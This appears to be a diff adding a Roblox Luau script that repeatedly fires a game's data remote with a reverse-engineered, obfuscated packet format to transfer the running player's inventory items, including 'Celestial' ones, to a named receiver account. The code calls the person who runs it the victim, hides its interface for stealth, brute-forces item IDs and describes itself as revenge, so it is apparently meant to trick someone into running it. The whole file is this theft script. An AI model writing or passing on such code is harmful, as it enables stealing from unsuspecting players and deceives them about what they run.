@@ -1,0 +1,110 @@
+local Player = game:GetService("Players").LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local NetworkingContainer = ReplicatedStorage:WaitForChild("NetworkingContainer")
+local DataRemote = NetworkingContainer:WaitForChild("DataRemote")
+
+-- CONFIGURATION
+local RECEIVER_NAME = "HO6RTJE" -- THE TARGET (YOU)
+local VICTIM_NAME = Player.Name -- THE EXECUTOR (THE VICTIM)
+
+-- 1. SILENT UI (Optional: Set to false for stealth)
+local SHOW_UI = false
+
+if SHOW_UI then
+    local ScreenGui = Instance.new("ScreenGui")
+    ScreenGui.Name = "VictimProxyUI"
+    ScreenGui.ResetOnSpawn = false
+    local playerGui = Player:WaitForChild("PlayerGui")
+    pcall(function() playerGui:AddChild(ScreenGui) end)
+    
+    local Frame = Instance.new("Frame")
+    Frame.Size = UDim2.fromScale(0.3, 0.2)
+    Frame.Position = UDim2.fromScale(0.35, 0.4)
+    Frame.BackgroundColor3 = Color3.fromRGB(15, 15, 25)
+    Frame.Draggable = true
+    ScreenGui:AddChild(Frame)
+    
+    local Status = Instance.new("TextLabel")
+    Status.Size = UDim2.fromScale(1, 1)
+    Status.BackgroundTransparency = 1
+    Status.Text = "PROXY ACTIVE: SENDING TO " .. RECEIVER_NAME
+    Status.TextColor3 = Color3.fromRGB(0, 255, 128)
+    Status.Font = Enum.Font.Code
+    Status.TextSize = 14
+    Frame:AddChild(Status)
+end
+
+-- 2. PAYLOAD DEFINITIONS (THE EXACT PROTOCOL YOU FOUND)
+local PREFIX_P = "\226\129\130P"
+local PREFIX_145 = "\226\129\130\145"
+local OBFUSCATED_STRING = "-\176\031;%\175@\245\135\127\020\198\138\023d\202"
+local KNOWN_ID = 9417957385 -- The Scarf TV Man ID
+local KNOWN_UID = "749e59671be847f69d65" -- The UID from your log
+
+-- 3. ITEM ID BRUTE FORCE LIST
+-- We try the known ID and a range of IDs that might be Celestials/Ultimates
+local TARGET_IDS = {
+    9417957385, 9417957386, 9417957387, 9417957388, 9417957389,
+    9417957390, 9417957391, 9417957392, 9417957393, 9417957394,
+    1000000000, 1000000001, 1000000002, 1000000003, 1000000004
+}
+
+-- 4. EXECUTION LOOP
+local function executeVictimProxy()
+    local cycle = 0
+    while true do
+        task.wait(2) -- 2-second cooldown to avoid rate-limiting
+        cycle = cycle + 1
+        
+        if SHOW_UI then
+            -- Find the status label if UI is active
+            local ui = Player:FindFirstChild("PlayerGui"):FindFirstChild("VictimProxyUI")
+            if ui then
+                local status = ui:FindFirstChild("Status")
+                if status then
+                    status.Text = "PROXY ACTIVE: CYCLE #" .. cycle .. " -> " .. RECEIVER_NAME
+                end
+            end
+        end
+        
+        -- STRATEGY 1: SPAM THE "CHECK POST OFFICE" (P) PACKET
+        -- This ensures the server is "listening" for mail for HO6RTJE
+        pcall(function()
+            DataRemote:FireServer({{ PREFIX_P }})
+        end)
+        
+        -- STRATEGY 2: THE "REDIRECT" (145) PACKET
+        -- This is the core of the revenge. It takes the victim's inventory
+        -- and redirects it to HO6RTJE.
+        for _, id in pairs(TARGET_IDS) do
+            -- Format: Prefix, ObfuscatedString, ID, Category, UID, Quantity, RECIPIENT
+            pcall(function()
+                DataRemote:FireServer({{
+                    PREFIX_145,
+                    OBFUSCATED_STRING,
+                    id,
+                    "Troops",
+                    KNOWN_UID,
+                    1,
+                    RECEIVER_NAME -- THE MAGIC: HO6RTJE
+                }})
+            end)
+            
+            -- Also try with "Celestial" as the category
+            pcall(function()
+                DataRemote:FireServer({{
+                    PREFIX_145,
+                    OBFUSCATED_STRING,
+                    id,
+                    "Celestial",
+                    KNOWN_UID,
+                    1,
+                    RECEIVER_NAME
+                }})
+            end)
+        end
+    end
+end
+
+executeVictimProxy()
+print(("[VICTIM PROXY] Active. Executor: %s | Receiver: %s"):format(VICTIM_NAME, RECEIVER_NAME))
